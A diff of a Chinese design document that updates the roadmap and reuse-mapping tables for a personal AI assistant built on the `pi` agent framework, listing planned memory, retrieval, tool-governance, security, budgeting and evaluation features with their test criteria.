 | `PA-MEM-03` | 1000+ Markdown/PDF 结构感知切分、L1/L2 前缀与本地 Ollama 混合 RAG（FTS5+`bge-m3`+Rerank） | 一期 | §3.3 | 增量建索引单测 + 黄金集消融指标 |
-| `PA-TLS-01` | 工具元数据/风险分级校验、健康状态、单工具停用与 MCP 按需代理/权限撤销（`TLS-001/007`/`SEC-012`） | 一期 | §4.1–§4.2 | 注册拦截、停用与撤销调用单测 |
+| `PA-TLS-01` | 工具元数据/风险分级校验、健康状态、单工具停用与 MCP 权限查看/撤销（`TLS-001/007`/`SEC-012`） | 一期 | §4.1–§4.2 | 注册拦截、停用与撤销调用单测 |
 | `PA-TLS-02` | `analyze_visual` 云端视觉分析与媒体格式/大小/页数上限控制（`MM-004`） | 一期 | §4.1 | 超限拒绝单测 + PDF 图表实测 |
+| `PA-TLS-03` | 工具延迟加载与混合检索：复用 `pi` 原生 `deferred` / `toolsAdded` / `tool_search`、MCP 强制延迟、极简命名空间目录、L0/L1/L2 分级（`Bm25Ranker` + `bge-m3` RRF）、停用/撤销剔除与空搜熔断 | 一期 | §4.2 | 延迟加载、L1/L2 排序、黏性与剔除/熔断单测 |
 | `PA-SEC-01` | 路径边界校验、写前快照/Git 回滚与写后 Linter/YAML/双链自动验证 | 一期 | §4.3 | 越界拒绝、回滚与写后校验单测 |
 | `PA-SEC-02` | 两段式审批绑定具体动作+参数快照（变参重审）与按 `runId` 留存审计（`SEC-004`/`SEC-009`） | 一期 | §4.3 | 篡改参数失效单测 + 审计查询验证 |
 | `PA-SEC-03` | 上下文隔离的本地 Ollama Sidecar 与安全异常 **fail-closed** 规则（`SEC-010`/`TLS-008`） | 一期 | §4.3 | 上下文隔离与 Sidecar 断连阻断单测 |
-| `PA-SEC-04` | 明文密钥/Token 禁止写入记忆、普通日志与交付产物（`MEM-007`/`SEC-008`） | 一期 | §3.4 / §7.3 | 敏感凭证注入拦截单测 |
+| `PA-SEC-04` | 明文密钥/Token 及强标识 PII 禁止写入记忆、普通日志与交付产物（`MEM-007`/`SEC-008`） | 一期 | §3.2 / §3.4 / §7.3 | 敏感凭证/PII 注入拦截单测 |
 | `PA-SEC-05` | 副作用工具幂等键/防重入保护与 Windows Docker 断网只读沙箱（`TLS-009`/`NFR-003`） | 一期 | §4.1 / §5.1 / §5.3 | 重试防重入单测 + 容器边界实测 |
 | `PA-ASY-01` | 会话内安全打断占位符、队列编号补充、`monitor_shell` 与跨进程任务检查点恢复（`ORC-003`/`UX-005`） | 一期 | §6 | 中断协议合法性、队列与重启恢复单测 |
 | `PA-EVAL-01` | RAG 消融评估、E2E/轨迹前缀回归集（`Pass^3`）、异源 Judge Veto、Trace/预算与 `/feedback` | 一期 | §7 | 自动化评估流水线 + 预算停止验证 |
 | `PA-EVO-01` | 数据隔离契约、手动 `/evolve` 离线三类提案、不可自改可信根与产物激活率跟踪 | 一期 | §8–§9 | 数据契约、可信根拦截与回归验证 |
 | `PA-NFR-01` | 离线 Mock 测试、留存期清理、纯键盘 TUI 与 `pi` 版本锁定升级回归（`NFR-007~010`/`SEC-011`） | 一期 | §11.1 | 无网单测 + 清理验证 + 升级回归清单 |
+| `PA-RUN-03` | 结构化验收条件采集（`task_criteria`）与 `completed` 前逐条核对 | 一期 | §1.4 | 未满足条件拒绝 `completed` 单测 |
+| `PA-RUN-04` | Headless 脚本模式（print/JSON/RPC）、无人值守审批 fail-closed 与退出码 | 一期 | §6 | CLI 模式单测 + 审批拒绝验证 |
+| `PA-RUN-05` | 思考强度/采样参数可配、辅助轻量模型固定路由、窗口与价格表配置 | 一期 | §1.5 | 路由与参数注入单测 |
+| `PA-RUN-06` | 语义动作配额（`ActionBudget`）：订阅 `intent:sync:budget` 与单向棘轮（含 `limit: 0` 禁令）、两级快筛语义裁判、并发 `inFlight` 硬拦截、按 `event.isError` 成功计次、裁判失败分流（fail-closed）、`<agent_status>` 与自适应 TUI 状态栏、`/budget` 与 `session_tree` 恢复 | 一期 | §2.3 | 棘轮/快筛/并发穿透/fail-closed/分支重建/UI 切换单测 |
+| `PA-RUN-07` | 前置意图识别中枢（`intent-router`）：单次本地 `qwen3-4b` 推理、`pi.events` 同步屏障（`waitUntil` + `appendStatusFragment` 不改静态前缀）、异步 `memory_write` 旁路、选项 A 隐私单向切本地主模型、长粘贴截断、2000ms 降级、`session_tree` Replay、`/intent` 与 Bad Case 采集 | 一期 | §1.5 / §2.3 | 解耦/棘轮防注入/误报率/延迟降级/分支隔离单测 |
+| `PA-CTX-04` | `/rewind` 对话与文件联动回退、不可回滚副作用提示 | 一期 | §2.1 | 回退后会话与文件一致性单测 |
+| `PA-CTX-05` | 回答引用（路径/页码/原文/URL）确定性校验 | 一期 | §3.3 | 伪造引用拦截单测 |
+| `PA-CTX-06` | 项目级 `AGENTS.md`、自定义提示词命令与受控用户钩子 | 一期 | §2.2 | 加载、前缀稳定与钩子权限边界单测 |
+| `PA-MEM-04` | `/setup` 首次导入：预估、进度、断点续建、限速与导入报告 | 一期 | §3.5 | 中断续建单测 + 真实笔记导入实测 |
+| `PA-MEM-05` | docx/pptx/html/epub/图片笔记解析入库 | 一期 | §3.3 | 各格式解析与出处字段单测 |
+| `PA-MEM-06` | 核心用户画像全链路：无状态抽取过滤、防投毒硬闸门（`untrustedExternalInput`）、显隐式三重切分、候选池确定性晋升、有状态合并（`user_manual` 保护/防复生、`/memory undo`）、TTL/LRU 治理、方案 A 快照注入与离线评测（二期含兜底桶聚类建议槽位） | 一期（槽位聚类二期） | §2.1 / §3.2 / §7.2 / §11.1 | 抽取/切分/晋升/合并/`undo`/防投毒单测 + 画像评测集（Precision $\ge 92\%$、误写 $\le 3\%$） |
+| `PA-MEM-07` | M2 情景记忆演化与调度：Memory TOC 静态注入、`memory_search`/`memory_get` 两阶段拉取与双重阈值熔断、按分支水位线边界蒸馏与 `ADD/UPDATE/SUPERSEDE/NOOP` 四选一去重、`distill_jobs` 幂等队列与前台 GPU 让路 | 一期 | §2.1 / §3.1–§3.2 | Memory TOC/双重熔断/原始会话下钻/四选一/分支隔离/`distill_jobs` 错峰单测 |
+| `PA-SEC-06` | 宿主侧外联出口管控：污染标记、出站参数检查、域名策略、只读抓取 | 一期 | §4.4 | 注入外传场景拦截单测 |
+| `PA-SEC-07` | 云端外发通道说明、`cloud: deny` 标记与本地 OCR 通道 | 一期 | §3.4 | 标记内容不外发单测 |
+| `PA-SEC-08` | API Key 经 DPAPI 加密存储、启动时解密缓存、配置明文检测、不传入子进程 | 一期 | §3.4 | 明文配置拒绝单测 + 本机实测 |
+| `PA-SEC-09` | 宿主机白名单工具与 Git Bash 高危命令策略 | 一期 | §4.5 | 宿主命令路由与拦截单测 |
+| `PA-EVAL-02` | 日/月长期预算与 `/cost` 汇总 | 一期 | §7.3 | 跨会话累计与触顶拒绝单测 |
+| `PA-NFR-02` | 多实例跨进程文件锁与单写者索引 | 一期 | §11.1 | 并发写入单测 |
+| `PA-NFR-03` | 数据 `schema_version`、`/migrate` 与嵌入模型版本失效重建 | 一期 | §11.1 | 迁移与版本不一致单测 |
 | `PA-MA-01` | 星型只读子 Agent、HTML 跨模态 Reviewer、子 Agent 冲突升级（`ORC-007`）与 Curator 修剪 | 二期 | §9.3 / §10 | 二期并发、冲突升级与预算隔离测试 |
 
 ---
@@ -415,10 +614,11 @@ assistant-workspace/
 
 | 需求模块 | `pi` 现有能力（可直接复用） | 一期二次开发重点 |
 |---|---|---|
-| 核心循环、状态机与模型协议 | `packages/agent`、`packages/ai`（中立消息与流式工具循环） | 封装 `TaskRun` 状态机与 `runId`；校验 DeepSeek `reasoning_content` 回传与 Prompt Cache 统计；主模型故障暂停报错与空闲看门狗 |
-| System Prompt 与 Skills | `packages/coding-agent/src/core/system-prompt.ts`、`skills.ts` | 通过扩展组装个人助理静态前缀骨架 + 注入 `<user_profile>` + 事实/推断/假设区分纪律；新增笔记整理与数据处理首批 Skills |
-| 状态栏、会话管理与 TUI | `packages/coding-agent` TUI 渲染框架与会话 JSONL | 新增上下文末尾确定性 `<agent_status>` 注入、专用 `todo` 工具与纯键盘 TUI 实时 TODO 面板；新增 `/session` 会话生命周期管理命令 |
-| 上下文压缩与保真 | `packages/coding-agent/src/core/compaction/compaction.ts`、`session-manager.ts`（`context_edit`） | 通过扩展修正中文 token 估算与 70%–75% 阈值；补齐 L1 写时落盘冻结预览、L2 批量清噪声、外置状态/Pin/代码挂载 `SourceIndex`、熔断器与 `search_session_history` |
-| 记忆与本地混合 RAG | 无（全新模块） | 实现三层目录骨架、YAML Profile / JSONL Events、凭证写入守卫、`/memory` 控制命令、Markdown/PDF 结构感知切分、SQLite FTS5 中文 BM25 + Ollama `bge-m3` + Rerank 混合检索与 3 个 Agentic RAG 工具 |
-| 工具治理、视觉、安全与沙箱 | `packages/coding-agent/src/core/tools/`、`mcp-servers.ts` | 增补 `web_search` / `fetch_url` / `analyze_visual`（带媒体上限）/ HITL（参数绑定审批与审计）/ `monitor_shell` 与跨进程检查点恢复；实现工具元数据/停用治理、副作用幂等保护、目录边界、写前快照、写后自动校验、本地 Ollama Sidecar（fail-closed）与 Windows Docker 沙箱适配器；MCP 代理延迟发现与权限撤销 |
-| 自检、评估、留存与持续进化 | `packages/evals`（Docker 评估与报告骨架） | 扩展 RAG 召回率评估流水线、端到端与轨迹前缀回归集、异源 LLM-as-a-Judge、本地 Trace 账本（含脱敏与留存清理）、离线 Mock 测试、`/feedback`、`doctor` 命令与 `/evolve` 离线提案工作流 |
+| 核心循环、状态机与模型协议 | `packages/agent`、`packages/ai`、`ModelRegistry`、`/thinking`、`/model`、`RetrySettings`、`AuthStorageBackend`、`ModelRuntimeAuthOverrides`、`withFileMutationQueue` + `proper-lockfile` | 封装 `TaskRun` 状态机与 `runId`；辅助轻量模型固定路由；Windows DPAPI 适配 `AuthStorageBackend`；跨进程文件锁薄包装 `proper-lockfile`；空闲看门狗、重复指纹与主模型故障暂停报错 |
+| System Prompt 与 Skills | `packages/coding-agent/src/core/system-prompt.ts`、`skills.ts`、`ProjectTrustStore`、`/trust` | 通过扩展组装个人助理静态前缀骨架 + 注入 `<user_profile>`（方案 A）+ 事实/推断/假设区分纪律；新增笔记整理与数据处理首批 Skills；基于 `ProjectTrustStore` 叠加钩子哈希变更复核 |
+| 状态栏、会话管理与 TUI | `packages/coding-agent` TUI 渲染框架、`ReadonlyFooterDataProvider`、`pi.events`（`EventBus`）、`ctx.ui.setStatus`/`setWidget`/`notify`、`pi.appendEntry()`、`session_tree`、`/session` `/name` `/export` `/import` `/tree` `/fork` `/clone` `/resume`、`SessionSelectorComponent`、`streamingBehavior: "steer" \| "followUp"` | 新增上下文末尾确定性 `<agent_status>` 注入（复用 `ReadonlyFooterDataProvider` Git 分支）、专用 `todo` 工具与实时 TODO 面板；新增前置意图识别中枢 `intent-router`（`pi.events` 同步屏障 + `appendStatusFragment` + 公共 `qwen3-4b` 客户端 + `/intent`）与语义动作配额 `ActionBudget`（单向棘轮、`limit: 0` 禁令、两级快筛、`inFlight` 硬拦截、自适应状态栏与 `/budget`）；补充搜索/归档/安全删除会话命令；基于 `steer`/`followUp` 补充 `[未处理事件 i/N]` 编号与中断占位符标记 |
+| 上下文压缩与保真 | `packages/coding-agent/src/core/compaction/compaction.ts`、`session-manager.ts`（`context_edit`）、`truncateHead`/`truncateTail`/`formatSize` | 通过扩展修正中文 token 估算与双门限阈值；C1 复用 `truncateHead`/`truncateTail` 定向落盘至 `evidence/artifacts/`；C2 复用 `isSplitTurn` 两级切分，补齐外置状态/Pin/代码挂载 `SourceIndex`、2 次熔断器与 `search_session_history` |
+| 记忆与本地混合 RAG | `parseFrontmatter` / `stripFrontmatter`、`ctx.sessionManager.getBranch()` | 实现四区目录骨架、M1 核心用户画像子系统（6 槽位 YAML / `suppressed.yaml` / 冷归档 / 无状态 Extractor 含防投毒硬闸门 / 有状态 Merger / `/memory undo` / 快照缓存）、M2 情景记忆（Git 真相源 `events/YYYY-MM.jsonl` + `index/memory_index.sqlite` FTS5/向量、`state/state.sqlite` 队列与分支水位线、Memory TOC、`memory_search`/`memory_get` 与 `raw_pointers` 下钻、活跃主干边界蒸馏与 `ADD/UPDATE/SUPERSEDE/NOOP` 四选一、GPU 错峰让路）、明文凭证守卫、`/memory` 控制命令、Markdown/PDF 结构感知切分、SQLite FTS5 中文预分词 + Ollama `bge-m3` + Rerank 混合检索与知识库工具 |
+| 工具治理、视觉、安全与沙箱 | `createBashToolDefinition(BashOperations)`、`createMcpExtension`、`createToolSearchExtension`、`exposure: "deferred"`、`setActiveTools()`（`toolsAdded`）、`Bm25Ranker`/`ToolRanker`、`copyToClipboard`、`detectSupportedImageMimeTypeFromFile`/`resizeImage`/`convertToPng`、`getShellConfig`、`generateDiffString`/`renderDiff` | 增补 `web_search` / `fetch_url` / `analyze_visual`（复用图片工具与媒体上限）/ HITL（复用 Diff 预览 + 参数绑定审批与审计）/ `monitor_shell` 与跨进程检查点恢复；实现工具元数据/停用治理、副作用幂等保护、目录/外联出口边界、写前快照、写后自动校验、本地 Ollama Sidecar（fail-closed）与 `DockerBashOperations` 沙箱适配；基于 `createMcpExtension` + `createToolSearchExtension` 补极简能力目录、L2 `ToolRanker`（`bge-m3`+RRF）、`/mcp revoke` 审计与空搜熔断 |
+| 自检、评估、留存与持续进化 | `packages/evals`（Docker 评估与报告骨架）、`SessionStats`、`cache-stats.ts`、`generateUnifiedPatch`/`renderDiff` | 扩展 RAG 召回率与核心画像离线评测流水线、端到端与轨迹前缀回归集、异源 LLM-as-a-Judge、本地 Trace 账本（复用 `SessionStats`/`cache-stats.ts` 口径，含脱敏与留存清理）、离线 Mock 测试、`/feedback`、`doctor` 命令与 `/evolve` 离线提案工作流 |
+| 通用能力补强 | print / JSON / RPC 运行模式、`AGENTS.md` 上下文文件与提示词模板（`resource-loader.ts`、`prompt-templates.ts`） | Headless 封装、`/rewind`、外联出口管控、云端外发边界、宿主机命令策略、验收条件、引用校验、schema 迁移、`/setup` 导入向导、多格式解析与长期预算 `/cost` |
